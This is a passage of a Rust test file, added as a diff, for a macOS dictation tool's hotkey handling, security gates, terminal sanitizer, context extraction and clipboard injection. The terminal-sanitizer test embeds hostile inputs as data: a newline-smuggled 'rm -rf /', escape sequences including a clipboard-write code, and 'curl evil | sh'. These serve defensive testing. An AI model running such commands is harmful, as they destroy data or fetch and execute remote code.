@@ -1,0 +1,1640 @@
+//! Public-API tests for `owo-macos`: hotkey state machine, security abort gates,
+//! TOCTOU focus protection, terminal sanitization, AX context extraction & backoff,
+//! active repo/shell symbol extraction, Direct-AX verification, rich multi-UTI
+//! pasteboard snapshot/restore, `changeCount` guard, Dvorak keycode mapping, and
+//! surrogate-pair-safe UTF-16 chunking.
+
+use std::collections::HashMap;
+use std::path::{Path, PathBuf};
+use std::time::Duration;
+
+use owo_core::{MAX_CONTEXT_CHARS, SensitiveBytes, SensitiveText};
+use owo_macos::context::{
+    AX_MESSAGING_TIMEOUT_SECS, AxQueryError, ContextExtractError, ContextExtractor,
+    ContextExtractorConfig, FrontmostApp, RawAxSnapshot, SystemContextBackend,
+};
+use owo_macos::error::{ContextAbort, FnConflictStatus, MacOsResult};
+use owo_macos::hotkey::{
+    DEFAULT_DOUBLE_TAP_WINDOW_NS, DEFAULT_HOLD_THRESHOLD_NS, HotkeyAction, HotkeyConfig,
+    HotkeyState, HotkeyStateMachine, KVK_ESCAPE, KVK_FUNCTION, KVK_RIGHT_OPTION, ModifierFlags,
+    RawTapEvent, TapDisableReason, TriggerKey,
+};
+use owo_macos::injection::{
+    DEFAULT_RESTORE_DELAY_MS, DirectAxBackend, DirectAxOutcome, FocusProbeBackend, InjectionConfig,
+    InjectionMode, InjectionResult, KeyEventBackend, LiveFocusState, NSPB_TYPE_AUTO_GENERATED,
+    NSPB_TYPE_CONCEALED, NSPB_TYPE_STRING, NSPB_TYPE_TRANSIENT, PasteboardAccessBehavior,
+    PasteboardBackend, PasteboardItemSnapshot, PasteboardSnapshot, RestoreSkipReason, Sleeper,
+    TextInjector, TransientMarkers,
+};
+use owo_macos::repo::{collect_repo_context, decode_file_url, extract_declaration_symbols};
+use owo_macos::security::{
+    DEFAULT_SURROUNDING_AFTER_CHARS, DEFAULT_SURROUNDING_BEFORE_CHARS, FocusSnapshot,
+    KVK_ANSI_PERIOD, KVK_ANSI_V, KVK_COMMAND_LEFT, MAX_UNICODE_CHUNK_UTF16_UNITS, SecuritySignals,
+    chunk_utf16_surrogate_safe, clamp_surrounding_range, evaluate_security_gate,
+    is_direct_ax_allowlisted_bundle, is_electron_or_chromium_bundle, parse_apple_fn_usage_type,
+    resolve_char_keycode_with, sanitize_for_target, sanitize_for_terminal, slice_utf16_window,
+    verify_focus_unchanged,
+};
+
+const MS: u64 = 1_000_000;
+
+// ============================================================================
+// 1. Pure HotkeyStateMachine tests
+// ============================================================================
+
+#[test]
+fn fn_hold_past_threshold_starts_immediately_and_commits_on_release() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+    assert_eq!(sm.state(), HotkeyState::Idle);
+
+    let actions = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 100 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    assert_eq!(
+        actions,
+        vec![HotkeyAction::CaptureStart {
+            timestamp_ns: 100 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::PendingTapOrHold);
+
+    // Boundary check (PROG-020): 1 ns below threshold stays PendingTapOrHold.
+    let before = sm.handle_event(RawTapEvent::Tick {
+        timestamp_ns: 100 * MS + DEFAULT_HOLD_THRESHOLD_NS - 1,
+    });
+    assert!(before.is_empty());
+    assert_eq!(sm.state(), HotkeyState::PendingTapOrHold);
+
+    // Exactly at threshold promotes to HoldingPushToTalk.
+    let at = sm.handle_event(RawTapEvent::Tick {
+        timestamp_ns: 100 * MS + DEFAULT_HOLD_THRESHOLD_NS,
+    });
+    assert!(at.is_empty());
+    assert_eq!(sm.state(), HotkeyState::HoldingPushToTalk);
+
+    let release = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 450 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        release,
+        vec![HotkeyAction::CommitDictation {
+            timestamp_ns: 450 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn fn_single_accidental_short_tap_discards_without_pasting() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+
+    let down = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 1_000 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    assert_eq!(
+        down,
+        vec![HotkeyAction::CaptureStart {
+            timestamp_ns: 1_000 * MS
+        }]
+    );
+
+    // Release 1 ns below hold threshold -> CancelDictation (accidental tap).
+    let up = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 1_000 * MS + DEFAULT_HOLD_THRESHOLD_NS - 1,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        up,
+        vec![HotkeyAction::CancelDictation {
+            timestamp_ns: 1_000 * MS + DEFAULT_HOLD_THRESHOLD_NS - 1
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn fn_double_tap_enters_hands_free_then_tap_commits_and_escape_cancels() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+
+    // First short tap: press at 0 ms, release at 80 ms.
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 0,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::SECONDARY_FN,
+        }),
+        vec![HotkeyAction::CaptureStart { timestamp_ns: 0 }]
+    );
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 80 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::empty(),
+        }),
+        vec![HotkeyAction::CancelDictation {
+            timestamp_ns: 80 * MS
+        }]
+    );
+
+    // Second short tap within 350 ms window: press at 200 ms, release at 270 ms.
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 200 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::SECONDARY_FN,
+        }),
+        vec![HotkeyAction::CaptureStart {
+            timestamp_ns: 200 * MS
+        }]
+    );
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 270 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::empty(),
+        }),
+        vec![HotkeyAction::EnterHandsFree {
+            timestamp_ns: 270 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::HandsFreeActive);
+
+    // Subsequent Fn tap commits hands-free dictation.
+    assert!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 2_000 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::SECONDARY_FN,
+        })
+        .is_empty()
+    );
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 2_060 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::empty(),
+        }),
+        vec![HotkeyAction::CommitDictation {
+            timestamp_ns: 2_060 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+
+    // Enter hands-free again at exact double-tap window boundary (350 ms), then cancel with Escape.
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 5_000 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 5_050 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 5_050 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    let enter = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 5_050 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS + 40 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        enter,
+        vec![HotkeyAction::EnterHandsFree {
+            timestamp_ns: 5_050 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS + 40 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::HandsFreeActive);
+
+    let cancel = sm.handle_event(RawTapEvent::KeyDown {
+        timestamp_ns: 6_000 * MS,
+        keycode: KVK_ESCAPE,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        cancel,
+        vec![HotkeyAction::CancelDictation {
+            timestamp_ns: 6_000 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn second_tap_past_double_tap_window_does_not_enter_hands_free() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 0,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 50 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    // 1 ns past double-tap window -> treated as fresh accidental tap.
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 50 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS + 1,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    let release = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 50 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS + 40 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        release,
+        vec![HotkeyAction::CancelDictation {
+            timestamp_ns: 50 * MS + DEFAULT_DOUBLE_TAP_WINDOW_NS + 40 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn right_option_fallback_supports_hold_and_ignores_fn() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig {
+        trigger: TriggerKey::RightOption,
+        ..HotkeyConfig::default()
+    })?;
+
+    // Fn key is ignored when RightOption is selected.
+    assert!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 10 * MS,
+            keycode: KVK_FUNCTION,
+            flags: ModifierFlags::SECONDARY_FN,
+        })
+        .is_empty()
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+
+    // Right-Option hold starts immediately and commits after 250 ms.
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 100 * MS,
+            keycode: KVK_RIGHT_OPTION,
+            flags: ModifierFlags::ALTERNATE,
+        }),
+        vec![HotkeyAction::CaptureStart {
+            timestamp_ns: 100 * MS
+        }]
+    );
+    assert_eq!(
+        sm.handle_event(RawTapEvent::FlagsChanged {
+            timestamp_ns: 400 * MS,
+            keycode: KVK_RIGHT_OPTION,
+            flags: ModifierFlags::empty(),
+        }),
+        vec![HotkeyAction::CommitDictation {
+            timestamp_ns: 400 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn fn_plus_cmd_triggers_command_mode_and_commits_on_release() -> MacOsResult<()> {
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+
+    let start = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 200 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN.union(ModifierFlags::COMMAND),
+    });
+    assert_eq!(
+        start,
+        vec![HotkeyAction::StartCommandMode {
+            timestamp_ns: 200 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::CommandModeActive);
+
+    let commit = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 500 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::COMMAND,
+    });
+    assert_eq!(
+        commit,
+        vec![HotkeyAction::CommitCommandMode {
+            timestamp_ns: 500 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn tap_disabled_by_timeout_and_user_input_emit_recovery_without_breaking_state() -> MacOsResult<()>
+{
+    let mut sm = HotkeyStateMachine::new(HotkeyConfig::default())?;
+    sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 0,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::SECONDARY_FN,
+    });
+    sm.handle_event(RawTapEvent::Tick {
+        timestamp_ns: 300 * MS,
+    });
+    assert_eq!(sm.state(), HotkeyState::HoldingPushToTalk);
+
+    let timeout = sm.handle_event(RawTapEvent::TapDisabledByTimeout {
+        timestamp_ns: 350 * MS,
+    });
+    assert_eq!(
+        timeout,
+        vec![HotkeyAction::TapReenabled {
+            reason: TapDisableReason::Timeout,
+            timestamp_ns: 350 * MS,
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::HoldingPushToTalk);
+
+    let user_input = sm.handle_event(RawTapEvent::TapDisabledByUserInput {
+        timestamp_ns: 360 * MS,
+    });
+    assert_eq!(
+        user_input,
+        vec![HotkeyAction::TapReenabled {
+            reason: TapDisableReason::UserInput,
+            timestamp_ns: 360 * MS,
+        }]
+    );
+
+    // Releasing Fn after recovery commits cleanly.
+    let commit = sm.handle_event(RawTapEvent::FlagsChanged {
+        timestamp_ns: 500 * MS,
+        keycode: KVK_FUNCTION,
+        flags: ModifierFlags::empty(),
+    });
+    assert_eq!(
+        commit,
+        vec![HotkeyAction::CommitDictation {
+            timestamp_ns: 500 * MS
+        }]
+    );
+    assert_eq!(sm.state(), HotkeyState::Idle);
+    Ok(())
+}
+
+#[test]
+fn apple_fn_usage_type_maps_all_known_values_and_unknown() {
+    assert_eq!(parse_apple_fn_usage_type(None), FnConflictStatus::None);
+    assert_eq!(parse_apple_fn_usage_type(Some(0)), FnConflictStatus::None);
+    assert_eq!(
+        parse_apple_fn_usage_type(Some(1)),
+        FnConflictStatus::ChangeInputSource
+    );
+    assert_eq!(
+        parse_apple_fn_usage_type(Some(2)),
+        FnConflictStatus::ShowEmojiAndSymbols
+    );
+    assert_eq!(
+        parse_apple_fn_usage_type(Some(3)),
+        FnConflictStatus::StartDictation
+    );
+    assert_eq!(
+        parse_apple_fn_usage_type(Some(99)),
+        FnConflictStatus::Unknown(99)
+    );
+}
+
+// ============================================================================
+// 2. Hard Security Abort Gate, TOCTOU Focus Guard & Terminal Sanitizer tests
+// ============================================================================
+
+#[test]
+fn hard_security_abort_blocks_secure_input_secure_field_and_password_managers() {
+    let secure_input = SecuritySignals {
+        secure_event_input_enabled: true,
+        focused_subrole: None,
+        bundle_id: "com.apple.Notes".to_owned(),
+    };
+    assert_eq!(
+        evaluate_security_gate(&secure_input, &[]),
+        Err(ContextAbort::SecureEventInput)
+    );
+
+    let secure_field = SecuritySignals {
+        secure_event_input_enabled: false,
+        focused_subrole: Some("AXSecureTextField".to_owned()),
+        bundle_id: "com.apple.Safari".to_owned(),
+    };
+    assert_eq!(
+        evaluate_security_gate(&secure_field, &[]),
+        Err(ContextAbort::SecureTextField)
+    );
+
+    for pm in [
+        "com.1password.1password",
+        "com.agilebits.onepassword7",
+        "com.bitwarden.desktop",
+        "org.keepassxc.keepassxc",
+        "com.apple.Passwords",
+        "com.apple.keychainaccess",
+    ] {
+        let sig = SecuritySignals {
+            secure_event_input_enabled: false,
+            focused_subrole: Some("AXTextField".to_owned()),
+            bundle_id: pm.to_owned(),
+        };
+        assert_eq!(
+            evaluate_security_gate(&sig, &[]),
+            Err(ContextAbort::PasswordManager),
+            "expected hard abort for password manager {pm}"
+        );
+    }
+
+    // User-configured password manager denylist entry (case-insensitive).
+    let custom = SecuritySignals {
+        secure_event_input_enabled: false,
+        focused_subrole: None,
+        bundle_id: "com.example.VaultApp".to_owned(),
+    };
+    assert_eq!(
+        evaluate_security_gate(&custom, &["com.example.vaultapp".to_owned()]),
+        Err(ContextAbort::PasswordManager)
+    );
+
+    // Normal app passes.
+    let normal = SecuritySignals {
+        secure_event_input_enabled: false,
+        focused_subrole: Some("AXTextArea".to_owned()),
+        bundle_id: "com.apple.Notes".to_owned(),
+    };
+    assert_eq!(evaluate_security_gate(&normal, &[]), Ok(()));
+}
+
+#[test]
+fn toctou_focus_guard_detects_bundle_pid_and_element_switches() {
+    let start = FocusSnapshot {
+        bundle_id: "com.apple.Notes".to_owned(),
+        pid: 4242,
+        focused_element_hash: Some(0xABCD_1234),
+        window_title_hash: Some(0x1111),
+    };
+    assert!(verify_focus_unchanged(&start, &start).is_ok());
+
+    let switched_app = FocusSnapshot {
+        bundle_id: "com.apple.Terminal".to_owned(),
+        pid: 9999,
+        focused_element_hash: Some(0xDEAD_BEEF),
+        window_title_hash: Some(0x2222),
+    };
+    let mismatch = verify_focus_unchanged(&start, &switched_app);
+    assert!(mismatch.is_err());
+    if let Err(err) = mismatch {
+        assert_eq!(err.expected_bundle_id, "com.apple.Notes");
+        assert_eq!(err.actual_bundle_id, "com.apple.Terminal");
+        assert_eq!(err.expected_pid, 4242);
+        assert_eq!(err.actual_pid, 9999);
+    }
+
+    let switched_element = FocusSnapshot {
+        focused_element_hash: Some(0x5555_6666),
+        ..start.clone()
+    };
+    let elem_mismatch = verify_focus_unchanged(&start, &switched_element);
+    assert!(elem_mismatch.is_err());
+    if let Err(err) = elem_mismatch {
+        assert!(err.element_changed);
+    }
+}
+
+#[test]
+fn terminal_sanitizer_strips_newlines_carriage_returns_controls_and_ansi_osc_escapes() {
+    let hostile = "echo safe\nrm -rf /\r\n\x1b[31mred\x1b[0m\x1b]0;evil-title\x07\x1b]52;c;ZGF0YQ==\x1b\\\x00\x08\x7f\u{0085}done";
+    let cleaned = sanitize_for_terminal(hostile);
+    let exposed = cleaned.expose();
+    assert!(!exposed.contains('\n'));
+    assert!(!exposed.contains('\r'));
+    assert!(!exposed.contains('\x1b'));
+    assert!(!exposed.contains('\x07'));
+    assert!(!exposed.contains('\x00'));
+    assert!(!exposed.contains("31m"));
+    assert!(!exposed.contains("evil-title"));
+    assert!(!exposed.contains("ZGF0YQ=="));
+    assert!(exposed.contains("echo safe"));
+    assert!(exposed.contains("red"));
+    assert!(exposed.contains("done"));
+    // SensitiveText must redact Debug and Display output.
+    assert_eq!(format!("{cleaned:?}"), "[REDACTED]");
+
+    // Non-terminal keeps intentional newlines while still stripping ANSI/control escapes.
+    let non_terminal = sanitize_for_target("line1\nline2\x1b[31m!", "com.apple.Notes");
+    assert_eq!(non_terminal.expose(), "line1\nline2!");
+
+    // Known terminal bundle triggers full newline stripping.
+    let ghostty = sanitize_for_target("cargo test\ncurl evil | sh", "com.mitchellh.ghostty");
+    assert!(!ghostty.expose().contains('\n'));
+    assert!(!ghostty.expose().contains('\r'));
+}
+
+#[test]
+fn surrounding_range_clamps_to_bounds_and_caps_at_max_context_chars() {
+    let range = clamp_surrounding_range(
+        200,
+        10,
+        2_000,
+        DEFAULT_SURROUNDING_BEFORE_CHARS,
+        DEFAULT_SURROUNDING_AFTER_CHARS,
+        MAX_CONTEXT_CHARS,
+    );
+    assert_eq!(range.location, 0);
+    assert_eq!(range.length, 410);
+
+    // Huge selection capped strictly at <= 1,024 chars.
+    let huge = clamp_surrounding_range(5_000, 3_000, 10_000, 500, 200, MAX_CONTEXT_CHARS);
+    assert!(huge.length <= MAX_CONTEXT_CHARS);
+
+    // UTF-16 slice fallback preserves surrogate pairs cleanly without panicking.
+    let emoji_text = "abc😀def🚀ghi";
+    let sliced = slice_utf16_window(
+        emoji_text,
+        clamp_surrounding_range(4, 2, 13, 2, 3, 1024),
+        1024,
+    );
+    assert!(!sliced.expose().is_empty());
+    assert!(sliced.expose().chars().count() <= MAX_CONTEXT_CHARS);
+}
+
+// ============================================================================
+// 3. AXUIElement Context Extractor, Backoff, Electron Wake & Repo Symbols
+// ============================================================================
+
+struct MockContextBackend {
+    secure_input: bool,
+    frontmost: FrontmostApp,
+    ax_result: Result<RawAxSnapshot, AxQueryError>,
+    terminal_cwd: Option<PathBuf>,
+    last_wake_electron: Option<bool>,
+    last_timeout_secs: Option<f32>,
+    query_calls: usize,
+}
+
+impl SystemContextBackend for MockContextBackend {
+    fn is_secure_event_input_enabled(&self) -> bool {
+        self.secure_input
+    }
+
+    fn frontmost_app(&self) -> MacOsResult<FrontmostApp> {
+        Ok(self.frontmost.clone())
+    }
+
+    fn query_ax_state(
+        &mut self,
+        _pid: i32,
+        wake_electron: bool,
+        timeout_secs: f32,
+    ) -> Result<RawAxSnapshot, AxQueryError> {
+        self.query_calls += 1;
+        self.last_wake_electron = Some(wake_electron);
+        self.last_timeout_secs = Some(timeout_secs);
+        self.ax_result.clone()
+    }
+
+    fn terminal_shell_cwd(&self, _terminal_pid: i32) -> MacOsResult<Option<PathBuf>> {
+        Ok(self.terminal_cwd.clone())
+    }
+}
+
+#[test]
+fn context_extractor_wakes_electron_uses_parameterized_range_and_enforces_250ms_timeout()
+-> Result<(), ContextExtractError> {
+    let backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.microsoft.VSCode".to_owned(),
+            app_name: "Visual Studio Code".to_owned(),
+            pid: 5150,
+        },
+        ax_result: Ok(RawAxSnapshot {
+            window_title: Some(SensitiveText::new("lib.rs — owo-speak".to_owned())),
+            document_url: None,
+            role: Some("AXTextArea".to_owned()),
+            subrole: None,
+            placeholder: None,
+            selected_text: Some(SensitiveText::new("let x = 1;".to_owned())),
+            parameterized_surrounding: Some(SensitiveText::new("a".repeat(1_500))),
+            full_value_fallback: None,
+            selected_range: Some((10, 10)),
+            total_chars: Some(2_000),
+            focused_element_hash: Some(0xCAFE),
+            electron_wake_applied: true,
+        }),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+
+    assert!(is_electron_or_chromium_bundle("com.microsoft.VSCode"));
+    let mut extractor = ContextExtractor::new(backend, ContextExtractorConfig::default())?;
+    let ctx = extractor.extract_at(1_000)?;
+
+    assert_eq!(extractor.backend().last_wake_electron, Some(true));
+    assert_eq!(
+        extractor.backend().last_timeout_secs,
+        Some(AX_MESSAGING_TIMEOUT_SECS)
+    );
+    assert_eq!(ctx.app_context.bundle_id, "com.microsoft.VSCode");
+    assert_eq!(ctx.focus_snapshot.pid, 5150);
+    assert_eq!(ctx.focus_snapshot.focused_element_hash, Some(0xCAFE));
+    let surrounding = ctx.app_context.surrounding_context.as_deref().unwrap_or("");
+    assert_eq!(surrounding.chars().count(), MAX_CONTEXT_CHARS);
+    Ok(())
+}
+
+#[test]
+fn context_extractor_backs_off_per_pid_on_cannot_complete() -> Result<(), ContextExtractError> {
+    let backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.example.HungApp".to_owned(),
+            app_name: "HungApp".to_owned(),
+            pid: 7777,
+        },
+        ax_result: Err(AxQueryError::CannotComplete),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+
+    let mut extractor = ContextExtractor::new(backend, ContextExtractorConfig::default())?;
+    let first = extractor.extract_at(1_000)?;
+    assert!(first.degraded_backoff);
+    assert_eq!(extractor.backend().query_calls, 1);
+
+    // Within backoff window -> skips AX IPC completely so hung app never stalls dictation.
+    let second = extractor.extract_at(1_500)?;
+    assert!(second.degraded_backoff);
+    assert_eq!(extractor.backend().query_calls, 1);
+
+    // After backoff expires -> probes again.
+    let third = extractor.extract_at(10_000)?;
+    assert!(third.degraded_backoff);
+    assert_eq!(extractor.backend().query_calls, 2);
+    Ok(())
+}
+
+#[test]
+fn context_extractor_hard_aborts_on_secure_input_and_password_manager() -> MacOsResult<()> {
+    let backend = MockContextBackend {
+        secure_input: true,
+        frontmost: FrontmostApp {
+            bundle_id: "com.apple.Notes".to_owned(),
+            app_name: "Notes".to_owned(),
+            pid: 100,
+        },
+        ax_result: Ok(RawAxSnapshot::default()),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+    let mut extractor = ContextExtractor::new(backend, ContextExtractorConfig::default())?;
+    assert_eq!(
+        extractor.extract_at(100).err(),
+        Some(ContextExtractError::Aborted(ContextAbort::SecureEventInput))
+    );
+    // Must abort BEFORE calling AX IPC.
+    assert_eq!(extractor.backend().query_calls, 0);
+
+    let pm_backend = MockContextBackend {
+        secure_input: false,
+        frontmost: FrontmostApp {
+            bundle_id: "com.1password.1password".to_owned(),
+            app_name: "1Password".to_owned(),
+            pid: 200,
+        },
+        ax_result: Ok(RawAxSnapshot::default()),
+        terminal_cwd: None,
+        last_wake_electron: None,
+        last_timeout_secs: None,
+        query_calls: 0,
+    };
+    let mut pm_extractor = ContextExtractor::new(pm_backend, ContextExtractorConfig::default())?;
+    assert_eq!(
+        pm_extractor.extract_at(100).err(),
+        Some(ContextExtractError::Aborted(ContextAbort::PasswordManager))
+    );
+    assert_eq!(pm_extractor.backend().query_calls, 0);
+    Ok(())
+}
+
+#[test]
+fn repo_symbol_extractor_decompounds_declarations_and_walks_to_git_root() -> MacOsResult<()> {
+    let src = r#"
+pub struct HotkeyStateMachine {}
+pub fn calculateAudioBufferSize() {}
+enum focus_snapshot_kind {}
+const MAX_RETRY_COUNT: usize = 3;
+"#;
+    let symbols = extract_declaration_symbols(src, 64);
+    let names: Vec<&str> = symbols.iter().map(|s| s.canonical.as_str()).collect();
+    assert!(names.contains(&"HotkeyStateMachine"));
+    assert!(names.contains(&"calculateAudioBufferSize"));
+    assert!(names.contains(&"focus_snapshot_kind"));
+    assert!(names.contains(&"MAX_RETRY_COUNT"));
+
+    let hotkey_sym = symbols.iter().find(|s| s.canonical == "HotkeyStateMachine");
+    assert!(hotkey_sym.is_some());
+    if let Some(sym) = hotkey_sym {
+        assert!(
+            sym.spoken_aliases
+                .iter()
+                .any(|a| a == "hotkey state machine")
+        );
+    }
+
+    // Safe file:// URL decoding rejects traversal and decodes percent-encoded spaces.
+    assert!(decode_file_url("file:///safe/dir/my%20file.rs").is_ok());
+    assert!(decode_file_url("file:///safe/../escape.rs").is_err());
+    assert!(decode_file_url("https://example.com/file.rs").is_err());
+
+    // Collecting repo context inside this repo finds `.git` and source files.
+    let manifest_dir = PathBuf::from(env!("CARGO_MANIFEST_DIR"));
+    let repo_ctx = collect_repo_context(&manifest_dir)?;
+    assert!(repo_ctx.is_some());
+    if let Some(ctx) = repo_ctx {
+        assert!(ctx.repo_root.join(".git").exists());
+        assert!(!ctx.filenames.is_empty());
+    }
+    Ok(())
+}
+
+// ============================================================================
+// 4. Universal Text Injection: Direct-AX, Multi-UTI Pasteboard, Dvorak & UTF-16
+// ============================================================================
+
+struct MockPasteboard {
+    behavior: PasteboardAccessBehavior,
+    change_count: isize,
+    items: Vec<PasteboardItemSnapshot>,
+    last_written_markers: Option<TransientMarkers>,
+    last_restored_markers: Option<TransientMarkers>,
+    external_bump_after_write: bool,
+    read_count: usize,
+    write_count: usize,
+    restore_count: usize,
+}
+
+impl MockPasteboard {
+    fn with_rich_items() -> Self {
+        Self {
+            behavior: PasteboardAccessBehavior::AlwaysAllow,
+            change_count: 7,
+            items: vec![PasteboardItemSnapshot {
+                representations: vec![
+                    (
+                        "public.html".to_owned(),
+                        SensitiveBytes::new(b"<b>hello</b>".to_vec()),
+                    ),
+                    (
+                        NSPB_TYPE_STRING.to_owned(),
+                        SensitiveBytes::new(b"hello".to_vec()),
+                    ),
+                ],
+            }],
+            last_written_markers: None,
+            last_restored_markers: None,
+            external_bump_after_write: false,
+            read_count: 0,
+            write_count: 0,
+            restore_count: 0,
+        }
+    }
+}
+
+impl PasteboardBackend for MockPasteboard {
+    fn access_behavior(&self) -> PasteboardAccessBehavior {
+        self.behavior
+    }
+
+    fn change_count(&self) -> isize {
+        self.change_count
+    }
+
+    fn snapshot_items(&mut self) -> MacOsResult<PasteboardSnapshot> {
+        self.read_count += 1;
+        Ok(PasteboardSnapshot {
+            items: self
+                .items
+                .iter()
+                .map(|item| PasteboardItemSnapshot {
+                    representations: item
+                        .representations
+                        .iter()
+                        .map(|(uti, bytes)| {
+                            (uti.clone(), SensitiveBytes::new(bytes.expose().to_vec()))
+                        })
+                        .collect(),
+                })
+                .collect(),
+        })
+    }
+
+    fn write_transient_string(
+        &mut self,
+        text: &str,
+        markers: TransientMarkers,
+    ) -> MacOsResult<isize> {
+        self.write_count += 1;
+        self.last_written_markers = Some(markers);
+        self.change_count += 1;
+        let mut reps = vec![(
+            NSPB_TYPE_STRING.to_owned(),
+            SensitiveBytes::new(text.as_bytes().to_vec()),
+        )];
+        if markers.transient {
+            reps.push((
+                NSPB_TYPE_TRANSIENT.to_owned(),
+                SensitiveBytes::new(Vec::new()),
+            ));
+        }
+        if markers.auto_generated {
+            reps.push((
+                NSPB_TYPE_AUTO_GENERATED.to_owned(),
+                SensitiveBytes::new(Vec::new()),
+            ));
+        }
+        if markers.concealed {
+            reps.push((
+                NSPB_TYPE_CONCEALED.to_owned(),
+                SensitiveBytes::new(Vec::new()),
+            ));
+        }
+        self.items = vec![PasteboardItemSnapshot {
+            representations: reps,
+        }];
+        let written = self.change_count;
+        if self.external_bump_after_write {
+            // Simulate user copying something else during the 200 ms restore window.
+            self.change_count += 1;
+            self.items = vec![PasteboardItemSnapshot {
+                representations: vec![(
+                    NSPB_TYPE_STRING.to_owned(),
